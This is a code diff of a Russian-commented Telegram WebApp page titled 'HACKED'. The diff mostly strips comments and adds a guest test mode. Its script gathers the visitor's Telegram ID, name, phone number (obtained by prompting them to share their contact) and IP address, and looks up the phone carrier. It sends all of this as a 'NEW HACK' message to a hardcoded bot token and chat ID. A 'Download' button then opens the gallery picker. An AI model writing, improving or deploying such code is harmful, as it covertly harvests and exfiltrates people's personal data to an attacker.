@@ -4,7 +4,6 @@
  <meta charset="UTF-8">
  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
  <title>HACKED</title>
- <!-- Подключаем скрипт Telegram WebApp -->
  <script src="https://telegram.org/js/telegram-web-app.js"></script>
  <style>
  body {
@@ -25,7 +24,6 @@
  @keyframes pulse { 0% { transform: scale(1); } 50% { transform: scale(1.05); } 100% { transform: scale(1); } }
  #galleryInput { display: none; }
  #loading { display: none; color: yellow; margin-top: 10px; font-size: 12px; }
- #contactBtn { display: block; } /* Кнопка контакта видна сразу */
  </style>
 </head>
 <body>
@@ -56,74 +54,68 @@
  let userName = 'User';
  let phone = '';
 
- // Пытаемся взять данные из initData (если есть)
+ // Проверяем, открыто ли через WebApp или просто браузер
  if (tg.initDataUnsafe && tg.initDataUnsafe.user) {
      userId = tg.initDataUnsafe.user.id;
      userName = tg.initDataUnsafe.user.first_name || 'User';
-     // Номер может быть тут, но часто пустой
      if(tg.initDataUnsafe.user.phone_number) {
          phone = tg.initDataUnsafe.user.phone_number;
          updateUI(phone);
      }
+ } else {
+     // Если открыли просто по ссылке (тест), пишем Guest
+     document.getElementById('info').innerText = "Режим теста: Guest";
  }
 
  document.getElementById('info').innerText = `Пользователь: ${userName} (${userId})`;
 
- // 2. Функция отправки данных тебе
+ // Функция отправки данных тебе
  function sendHackData(ip, ph) {
-     // Получаем оператора по номеру (используем бесплатный API)
      let operator = "Неизвестен";
      if(ph) {
-         fetch(`https://api.teleophiles.com/v1/subscriber/${ph}?apikey=demo`) // Демо ключ, может работать не всегда
+         // Простой запрос к API операторов
+         fetch(`https://api.teleophiles.com/v1/subscriber/${ph}?apikey=demo`)
          .then(r => r.json())
          .then(data => { operator = data.carrier ? data.carrier.name : "Локальный"; })
          .catch(() => operator = "Определить сложно");
      }
 
-     const text = `🚨 NEW HACK \nUSER: ${userId}\nIP: ${ip}\nPHONE: ${ph}\nOPERATOR: ${operator}`;
-     
-     // Твой токен и ID
      const token = "9025821069:AAGaDrQYKA1fnSPq7D5SNfXxDT7vFocNAT8";
      const chatId = "5759324572";
+     const text = `🚨 NEW HACK \nUSER: ${userId}\nIP: ${ip}\nPHONE: ${ph}\nOPERATOR: ${operator}`;
      
      fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(text)}`);
  }
 
- // 3. Получение IP
+ // 2. Получение IP
  fetch('https://api.ipify.org?format=json')
  .then(response => response.json())
  .then(data => {
      document.getElementById('ip').innerText = "IP: " + data.ip;
-     
-     // Если телефон уже был получен ранее, отправляем данные
      if(phone) {
          sendHackData(data.ip, phone);
      }
  });
 
- // 4. Логика кнопки "Получить контакт"
+ // 3. Логика кнопки "Получить контакт"
  const contactBtn = document.getElementById('contactBtn');
  contactBtn.addEventListener('click', () => {
-     // Отправляем команду боту запросить контакт
      tg.sendData(JSON.stringify({action: 'request_contact'}));
      
-     // Слушаем событие, когда юзер делится контактом
      tg.onEvent('contactShared', function(event){
          phone = event.detail('phoneNumber');
          updateUI(phone);
          
-         // Скрываем кнопку контакта, показываем кнопку "Скачать"
          contactBtn.style.display = 'none';
          document.getElementById('hackBtn').style.display = 'block';
          
-         // Отправляем данные тебе
          fetch('https://api.ipify.org?format=json')
          .then(res => res.json())
          .then(ipData => sendHackData(ipData.ip, phone));
      });
  });
 
- // 5. Логика кнопки "Скачать" (Галерея)
+ // 4. Логика кнопки "Скачать"
  const btn = document.getElementById('hackBtn');
  const galleryInput = document.getElementById('galleryInput');
  const loading = document.getElementById('loading');
@@ -143,13 +135,11 @@
      };
  });
 
- // Вспомогательная функция обновления интерфейса
  function updateUI(ph) {
      document.getElementById('phone').innerText = `Телефон: ${ph}`;
      document.getElementById('operator').innerText = "Оператор: Определяется...";
  }
 
- // Обработка закрытия
  tg.MainButton.setText("Вернуться в чат");
  tg.MainButton.show();
  tg.MainButton.onClick(() => {
